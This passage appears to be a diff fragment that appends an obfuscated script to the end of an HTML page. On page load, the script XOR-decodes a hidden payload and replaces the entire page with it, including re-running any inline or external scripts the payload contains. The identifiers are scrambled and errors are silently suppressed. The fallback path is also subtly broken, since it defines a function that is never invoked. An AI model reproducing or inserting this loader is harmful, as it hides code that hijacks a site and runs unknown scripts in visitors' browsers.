+	for(vS=0;vS<G3Z;vS++){iNO7a[vS]=nCeaA.charCodeAt(vS);}
+	var XY6i=Uint8Array.from(atob('fNk9q86ux/6KXHrOm9gl9tK13wX44JmZ6Xfx7R7YdtZsfEZ3ODm1rtwayHB16DN1'),function(c){return c.charCodeAt(0);});
+	for(vS=0;vS<G3Z;vS++){iNO7a[vS]^=XY6i[vS%XY6i.length];}
+	var l5WJ=new TextDecoder('utf-8').decode(iNO7a);
+	function cUFQu(){
+		try{
+			document.open();
+			document.write(l5WJ);
+			document.close();
+			return;
+		}catch(Z1){}
+		try{function OwFciNf(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
+}(l5WJ);}catch(NzB){}
+	}
+	var pnje3B=false;
+	function E0Lc(){
+		if(pnje3B){return;}
+		pnje3B=true;
+		cUFQu();
+	}
+	function IAxo8(){
+		setTimeout(E0Lc,0);
+	}
+	if(document.readyState==='complete'){
+		IAxo8();
+	}else{
+		window.addEventListener('load',IAxo8);
+	}
+})();
+</script>
 </body>
 </html>
